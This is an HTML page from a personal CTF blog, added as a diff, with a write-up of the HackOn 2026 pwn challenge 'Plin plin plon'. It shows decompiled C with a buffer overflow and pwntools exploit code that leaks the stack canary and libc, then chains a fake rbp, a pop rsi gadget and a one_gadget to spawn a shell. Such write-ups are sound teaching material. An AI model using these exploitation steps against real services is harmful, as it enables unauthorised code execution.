@@ -1,0 +1,440 @@
+<!DOCTYPE html>
+<html class="dark" lang="en">
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    <meta charset="utf-8"/>
+    <meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+    <title>Plin plin plon | figueron</title>
+    
+    <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries,typography"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&amp;display=swap" rel="stylesheet"/>
+    <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/>
+    
+    <script>
+        tailwind.config = {
+            darkMode: "class",
+            theme: {
+                extend: {
+                    colors: {
+                        "primary": "#22c55e",
+                        "primary-dim": "#15803d",
+                        "background-dark": "#000000",
+                        "surface": "#050505",
+                        "surface-highlight": "#0a0a0a",
+                        "border-subtle": "#262626",
+                        "text-muted": "#a3a3a3",
+                        "text-dim": "#525252",
+                    },
+                    fontFamily: { "display": ["Space Grotesk", "sans-serif"] },
+                },
+            },
+        }
+    </script>
+
+    <style>
+        body { background-color: #000000; color: #ffffff; }
+        .scanline { width: 100%; height: 1px; z-index: 10; background: rgba(255, 255, 255, 0.02); position: absolute; pointer-events: none; }
+        .terminal-glow { box-shadow: 0 0 15px rgba(255, 255, 255, 0.03); }
+        .custom-scrollbar::-webkit-scrollbar {
+            width: 4px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-track {
+            background: #000000;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb {
+            background: #333;
+            border-radius: 2px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb:hover {
+            background: #555;
+        }
+    </style>
+</head>
+
+<body class="bg-background-dark min-h-screen flex flex-col font-display selection:bg-white/20 selection:text-white">
+
+    <header class="border-b border-solid border-border-subtle bg-background-dark px-6 py-3 sticky top-0 z-50">
+    <div class="max-w-[1440px] mx-auto flex items-center justify-between">
+        <div class="flex items-center gap-8">
+            <a href="/" class="flex items-center gap-3 text-white group">
+                <div class="size-6 flex items-center justify-center text-primary group-hover:animate-pulse">
+                    <span class="material-symbols-outlined">terminal</span>
+                </div>
+                <h2 class="text-lg font-bold leading-tight tracking-tight uppercase">figueron:~/</h2>
+            </a>
+
+            <nav class="hidden md:flex items-center gap-6">
+
+                <a href="/whoami/" class="hover:text-primary transition-colors text-text-muted">/whoami</a>
+
+                <a class="text-sm font-medium transition-colors text-white border-b-2 border-white" 
+                   href="/challenges/">/challenges</a>
+
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
+                   href="/machines/">/machines</a>
+
+            </nav>
+        </div>
+    </div>
+</header>
+
+
+    <main class="flex-1 flex max-w-[1440px] mx-auto w-full p-6 gap-6 h-[calc(100vh-68px)]">
+        <aside class="w-64 flex flex-col gap-4 shrink-0 hidden md:flex">
+    
+    <div class="bg-surface border border-border-subtle p-4 rounded terminal-glow flex-1 overflow-y-auto custom-scrollbar">
+        
+        <div class="flex flex-col mb-6">
+            <h1 class="text-white text-xs font-bold tracking-[0.2em] uppercase">Directory_Tree</h1>
+            <p class="text-text-dim text-[10px] font-mono">
+                 /mnt/challenges 
+            </p>
+        </div>
+
+        <div class="flex flex-col gap-1">
+
+            
+                
+                <a href="/challenges/" class="flex items-center gap-3 px-3 py-2 rounded bg-white/5 border-l-2 border-white group transition-colors cursor-pointer">
+                    <span class="material-symbols-outlined text-primary text-sm group-hover:text-white">extension</span>
+                    <p class="text-white text-sm font-medium">/challenges</p>
+                </a>
+
+                <div class="ml-4 flex flex-col gap-1 mt-2">
+                    
+                    <div class="flex flex-col gap-1">
+                        <a href="/challenges/pwn/" class="flex items-center gap-2 px-2 py-1 text-text-muted hover:text-white group transition-colors">
+                            <span class="material-symbols-outlined text-xs group-hover:text-primary">folder_open</span>
+                            <span class="text-xs font-bold uppercase tracking-wider group-hover:text-primary">/pwn</span>
+                        </a>
+
+                        <div class="ml-3 pl-2 border-l border-border-subtle flex flex-col gap-1">
+                            <a href="/challenges/pwn/heap/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                                <span class="material-symbols-outlined text-[10px] text-text-muted">subdirectory_arrow_right</span>
+                                <span class="text-xs text-text-muted group-hover:text-white">heap</span>
+                            </a>
+                            <a href="/challenges/pwn/ret2win/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                                <span class="material-symbols-outlined text-[10px] text-text-muted">subdirectory_arrow_right</span>
+                                <span class="text-xs text-text-muted group-hover:text-white">ret2win</span>
+                            </a>
+                            <a href="/challenges/pwn/rop/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                                <span class="material-symbols-outlined text-[10px] text-primary">subdirectory_arrow_right</span>
+                                <span class="text-xs text-white group-hover:text-white">rop</span>
+                            </a>
+                            <a href="/challenges/pwn/kernel/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                                <span class="material-symbols-outlined text-[10px] text-text-muted">subdirectory_arrow_right</span>
+                                <span class="text-xs text-text-muted group-hover:text-white">kernel</span>
+                            </a>
+                        </div>
+                    </div>
+
+                    <a href="/challenges/rev/" class="flex items-center gap-2 px-2 py-2 mt-1 rounded hover:bg-white/5 group transition-colors">
+                        <span class="material-symbols-outlined text-xs text-text-muted group-hover:text-primary">settings_applications</span>
+                        <span class="text-sm text-text-muted group-hover:text-white">/rev</span>
+                    </a>
+                </div>
+
+            
+
+        </div>
+    </div>
+
+</aside>
+
+        
+<div class="flex flex-col gap-6">
+
+    <header class="border-b border-border-subtle pb-6 mb-6">
+        <h1 class="text-3xl font-bold text-white mb-2 font-mono">Plin plin plon</h1>
+        <div class="flex gap-4 text-xs text-text-dim font-mono">
+            <span>2026-02-24</span>
+            <span>Author: pwn_figueron</span>
+            <span>Size: 24KB</span>
+        </div>
+    </header>
+
+    <article class="prose prose-invert prose-green max-w-none">
+        <h1 id="intro">Intro</h1>
+<p>This was a challenge from HackOn 2026 CTF created by @lokete. It involved a <strong>buffer overflow</strong> vulnerability that allowed us to leak the stack canary and a libc address. With both leaks, we were able to compute the libc base and craft a <strong>ret2libc</strong> attack using a <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span> to spawn a shell.</p>
+<h1 id="leaking-canary">Leaking canary</h1>
+<p>Looking at the code given from ghidra, we can see that there is a <strong>buffer overflow</strong> vulnerability in the <em>plin()</em> function:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">plin</span>(<span style="color:#66d9ef">void</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">int</span> iVar1;
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">long</span> in_FS_OFFSET;
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> local_68 [<span style="color:#ae81ff">88</span>];
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">long</span> local_10;
+</span></span><span style="display:flex;"><span>  
+</span></span><span style="display:flex;"><span>  local_10 <span style="color:#f92672">=</span> <span style="color:#f92672">*</span>(<span style="color:#66d9ef">long</span> <span style="color:#f92672">*</span>)(in_FS_OFFSET <span style="color:#f92672">+</span> <span style="color:#ae81ff">0x28</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">read</span>(<span style="color:#ae81ff">0</span>,local_68,<span style="color:#ae81ff">0x80</span>);
+</span></span><span style="display:flex;"><span>    iVar1 <span style="color:#f92672">=</span> <span style="color:#a6e22e">strcmp</span>(local_68,<span style="color:#e6db74">&#34;plin plin plon&#34;</span>);
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (iVar1 <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>) <span style="color:#66d9ef">break</span>;
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">puts</span>(local_68);
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">if</span> (local_10 <span style="color:#f92672">!=</span> <span style="color:#f92672">*</span>(<span style="color:#66d9ef">long</span> <span style="color:#f92672">*</span>)(in_FS_OFFSET <span style="color:#f92672">+</span> <span style="color:#ae81ff">0x28</span>)) {
+</span></span><span style="display:flex;"><span>                    <span style="color:#75715e">/* WARNING: Subroutine does not return */</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">__stack_chk_fail</span>();
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">return</span>;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>This function runs in a loop and keeps reading and echoing user input into a local buffer. Each iteration reads 0x80 (128) bytes into a buffer that is only 88 bytes long, unless the string &ldquo;plin plin plon&rdquo; is detected in the input.</p>
+<p>Leaking the canary is quite straightforward. Since the program echoes our input back, we can overflow the buffer just enough to overwrite the first byte of the canary.</p>
+<p>The stack canary always starts with a null byte <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">\x00</span>. By sending 89 bytes, we overwrite that first null byte with a non‑zero value. When the program prints our input, it continues past the original buffer boundary and leaks the remaining 7 bytes of the canary.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>io<span style="color:#f92672">.</span>send(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">89</span>)
+</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">89</span>)
+</span></span><span style="display:flex;"><span>canary <span style="color:#f92672">=</span> u64(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">+</span> io<span style="color:#f92672">.</span>recv(<span style="color:#ae81ff">7</span>))
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;canario: </span><span style="color:#e6db74">{</span>hex(canary)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span></code></pre></div><h1 id="leaking-libc">Leaking libc</h1>
+<p>The next step is to leak a libc address in order to calculate the libc base. Since the <em>plin()</em> function runs in a loop, we can perform a second overflow to leak pointers remaining on the stack from previous function calls.</p>
+<p>By inspecting the stack in <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">PWNDBG</span>, we can see a return chain that eventually reaches libc. In particular, there is a saved return address pointing into <em>__libc_start_main+128</em>. This pointer is not directly reachable with a single 128‑byte overflow, since it is located further down the stack (inside the caller’s frame). However, before reaching that return address in memory, there is a saved base pointer at a fixed offset from the libc address that we can leak instead.</p>
+<p>
+  <img src="/assets/img/challengesImgs/Plin_plin_plon/2026-02-24_18h19_08.png" 
+  alt="Descripción"/>
+</p>
+<p>Since this saved RBP probably belongs to another libc function that PWNDBG didnt find and keeps a constant offset relative to <code>__libc_start_main</code>, leaking it is enough to calculate the libc base.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>io<span style="color:#f92672">.</span>send(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;B&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">88</span><span style="color:#f92672">+</span><span style="color:#ae81ff">8</span><span style="color:#f92672">*</span><span style="color:#ae81ff">4</span>))
+</span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;B&#34;</span><span style="color:#f92672">*</span>(<span style="color:#ae81ff">88</span><span style="color:#f92672">+</span><span style="color:#ae81ff">8</span><span style="color:#f92672">*</span><span style="color:#ae81ff">4</span>))
+</span></span><span style="display:flex;"><span>libc_leak <span style="color:#f92672">=</span> io<span style="color:#f92672">.</span>recv(<span style="color:#ae81ff">6</span>)
+</span></span><span style="display:flex;"><span>libc_leak <span style="color:#f92672">=</span> u64(libc_leak<span style="color:#f92672">.</span>ljust(<span style="color:#ae81ff">8</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span>))
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;random: </span><span style="color:#e6db74">{</span>hex(libc_leak)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span><span style="display:flex;"><span>libc_leak <span style="color:#f92672">=</span> libc_leak <span style="color:#f92672">+</span> <span style="color:#ae81ff">176</span> 
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Libc: </span><span style="color:#e6db74">{</span>hex(libc_leak)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span><span style="display:flex;"><span>libc<span style="color:#f92672">.</span>address <span style="color:#f92672">=</span> libc_leak <span style="color:#f92672">-</span> libc<span style="color:#f92672">.</span>sym[<span style="color:#e6db74">&#39;__libc_start_main&#39;</span>] <span style="color:#f92672">-</span> <span style="color:#ae81ff">0x80</span>
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Libc base: </span><span style="color:#e6db74">{</span>hex(libc<span style="color:#f92672">.</span>address)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span></code></pre></div><h1 id="setting-up-the-rop-chain">Setting up the ROP chain</h1>
+<p>Now that we have the canary and the libc base, we can build the ROP chain to spawn a shell.</p>
+<p>My first idea was to use a <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span>. However, every <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span> I found had constraints that were not satisfied in the current stack state.</p>
+<p>
+  <img src="/assets/img/challengesImgs/Plin_plin_plon/2026-02-24_18h31_55.png" 
+  alt="Descripción"/>
+</p>
+<p>Since we only have 40 bytes available for the ROP chain, building a full manual <strong>ret2libc</strong> chain (setting up <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rdi</span>, <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rsi</span>, <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rdx</span>, etc.) was not possible, as there simply wasn&rsquo;t enough space to fit all the required gadgets while keeping the stack properly aligned.</p>
+<p>Up until now, every time I used a <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span>, the constraints happened to be satisfied “by default”, so I never had to think about setting them up manually. After several failed attempts at crafting a traditional ROP chain, I decided to give it a go and try to satisfy the constraints of a <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span> manually.</p>
+<p>The <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span> I chose had the following constraints:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>0xebc88 execve<span style="color:#f92672">(</span><span style="color:#e6db74">&#34;/bin/sh&#34;</span>, rsi, rdx<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>constraints:
+</span></span><span style="display:flex;"><span>  address rbp-0x78 is writable
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>rsi<span style="color:#f92672">]</span> <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rsi <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rsi is a valid argv
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>rdx<span style="color:#f92672">]</span> <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rdx <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rdx is a valid envp
+</span></span></code></pre></div><p>Really not that difficult contstraints, but because I haven&rsquo;t done this before, it wasnt my first approach. This simple code make the work for setting up RSI, as RDX was already NULL by default:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>rop <span style="color:#f92672">=</span> ROP(libc)
+</span></span><span style="display:flex;"><span>one_gadget_offset <span style="color:#f92672">=</span> <span style="color:#ae81ff">0xebc88</span> 
+</span></span><span style="display:flex;"><span>gadget_final <span style="color:#f92672">=</span> libc<span style="color:#f92672">.</span>address <span style="color:#f92672">+</span> one_gadget_offset
+</span></span><span style="display:flex;"><span>POP_RSI <span style="color:#f92672">=</span> rop<span style="color:#f92672">.</span>find_gadget([<span style="color:#e6db74">&#39;pop rsi&#39;</span>, <span style="color:#e6db74">&#39;ret&#39;</span>])[<span style="color:#ae81ff">0</span>]
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>payload  <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;plin plin plon</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">88</span> <span style="color:#f92672">-</span> len(payload))
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(canary)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(POP_RSI)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(<span style="color:#ae81ff">0</span>)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(gadget_final)
+</span></span></code></pre></div><h1 id="handling-the-leave-ret">Handling the &ldquo;leave; ret&rdquo;</h1>
+<p>When we send the payload, we overwrite the return address of the <em>plin()</em> function with the address of our <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span>. However, there is a problem: the last instructions of <em>plin()</em> are <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">leave ; ret</span>, meaning that before returning to our <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span>, the function executes <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">leave</span>. This instruction does two things: it sets <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rsp</span> to the value of <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rbp</span> and then pops the top of the stack into <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rbp</span>.</p>
+<p>If we overwrite the saved RBP with an invalid value (for example <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">0x00</span>), the program crashes while executing <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">leave</span> before reaching the <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span>. If <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rbp</span> does not contain a valid mapped address, execution stops immediately.</p>
+<p>To prevent this, we need to provide a valid value as the saved <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rbp</span>. It doesn’t need to point to anything specific for our ROP chain, just to a valid mapped address so that the <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">leave</span> instruction can complete safely.</p>
+<p>A convenient choice is <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">libc.sym['environ']</span>, which points to the environment variables stored on the stack. Since we already know the libc base, we can calculate its address and use it as a valid target. By placing it as a fake <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">rbp</span>, the <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">leave ; ret</span> sequence completes successfully and our <span class="bg-black-900 text-green-500 border border-gray-700 px-1 rounded font-mono text-sm">one_gadget</span> is executed, giving us a shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>rop <span style="color:#f92672">=</span> ROP(libc)
+</span></span><span style="display:flex;"><span>one_gadget_offset <span style="color:#f92672">=</span> <span style="color:#ae81ff">0xebc88</span> 
+</span></span><span style="display:flex;"><span>gadget_final <span style="color:#f92672">=</span> libc<span style="color:#f92672">.</span>address <span style="color:#f92672">+</span> one_gadget_offset
+</span></span><span style="display:flex;"><span>POP_RSI <span style="color:#f92672">=</span> rop<span style="color:#f92672">.</span>find_gadget([<span style="color:#e6db74">&#39;pop rsi&#39;</span>, <span style="color:#e6db74">&#39;ret&#39;</span>])[<span style="color:#ae81ff">0</span>]
+</span></span><span style="display:flex;"><span>fake_rbp <span style="color:#f92672">=</span> libc<span style="color:#f92672">.</span>sym[<span style="color:#e6db74">&#39;environ&#39;</span>]
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>payload  <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;plin plin plon</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">88</span> <span style="color:#f92672">-</span> len(payload))
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(canary)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(fake_rbp)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(POP_RSI)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(<span style="color:#ae81ff">0</span>)
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">+=</span> p64(gadget_final)
+</span></span></code></pre></div><h1 id="exploit">Exploit</h1>
+<p>Exploit can be found <a href="https://github.com/F1gueron/writeups/blob/main/pwn/hackon2026/plin_plin_plonSolver.py">here</a></p>
+
+    </article>
+
+</div>
+
+
+        <aside class="w-72 flex flex-col gap-4 shrink-0 hidden lg:flex">
+    
+    <div class="bg-surface border border-border-subtle p-5 rounded terminal-glow">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">System_Status</h3>
+        <div class="flex flex-col gap-6">
+            <div class="flex flex-col gap-2">
+                <div class="flex justify-between text-[10px]">
+                    <span class="text-text-muted">POSTS_PUBLISHED</span>
+                    <span class="text-white">21</span>
+                </div>
+            </div>
+            
+            <div class="flex flex-col gap-3 p-3 bg-black rounded border border-border-subtle">
+                <span class="text-[10px] text-text-muted font-bold">LATEST_BREACH</span>
+                <p class="text-xs text-white leading-relaxed line-clamp-2">Plin plin plon</p>
+                <a class="text-[10px] text-white hover:underline font-bold" href="http://localhost:1313/challenges/pwn/rop/plin_plin_plon/">READ_LOG &gt;</a>
+            </div>
+            
+        </div>
+    </div>
+
+	
+    <div class="border border-border-subtle rounded bg-surface p-4">
+        <div class="mb-3 border-b border-border-subtle pb-2 flex justify-between items-center">
+            <h3 class="text-xs font-bold uppercase tracking-widest text-white">./contents_tree</h3>
+            <span class="text-[10px] text-primary animate-pulse">RDY</span>
+        </div>
+        
+        <nav id="TableOfContents" 
+						class="font-mono text-[11px] text-text-muted overflow-y-auto max-h-[60vh] custom-scrollbar [&_ul]:pl-4 [&_ul]:mt-1 
+                                [&_ul_ul]:pl-4 [&_ul_ul]:mt-0 [&_a]:block [&_a]:transition-colors [&_a:hover]:text-[#22c55e] [&_a:hover]:font-bold">
+						<nav id="TableOfContents">
+  <ul>
+    <li><a href="#intro">Intro</a></li>
+    <li><a href="#leaking-canary">Leaking canary</a></li>
+    <li><a href="#leaking-libc">Leaking libc</a></li>
+    <li><a href="#setting-up-the-rop-chain">Setting up the ROP chain</a></li>
+    <li><a href="#handling-the-leave-ret">Handling the &ldquo;leave; ret&rdquo;</a></li>
+    <li><a href="#exploit">Exploit</a></li>
+  </ul>
+</nav>
+				</nav>
+    </div>
+    
+
+
+    <div class="bg-surface border border-border-subtle p-5 rounded flex-1">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">
+            Target_Tags
+        </h3>	
+        
+        <div class="flex flex-wrap gap-2 font-mono">
+            
+            <a href="/tags/cve-2014-6271" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2014-6271</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-51467" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2023-51467</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-202242092" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2022–42092</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-32629" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-32629</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-38646" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-38646</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-4220" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-4220</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-20249264" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2024–9264</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/easy" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#easy</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[4]</span>
+            </a>
+            
+            <a href="/tags/medium" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#medium</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/polkit" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#polkit</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/pwn" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#pwn</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+            <a href="/tags/rev" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#rev</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[3]</span>
+            </a>
+            
+            <a href="/tags/xss" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#xss</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+        </div>
+        
+    </div>
+
+
+
+
+
+</aside>
+
+    </main>
+
+    <footer class="mt-auto border-t border-border-subtle py-3 px-6 bg-background-dark text-[10px] text-text-dim flex justify-between items-center">
+    <div class="flex gap-4">
+        <span>UPTIME: </span>
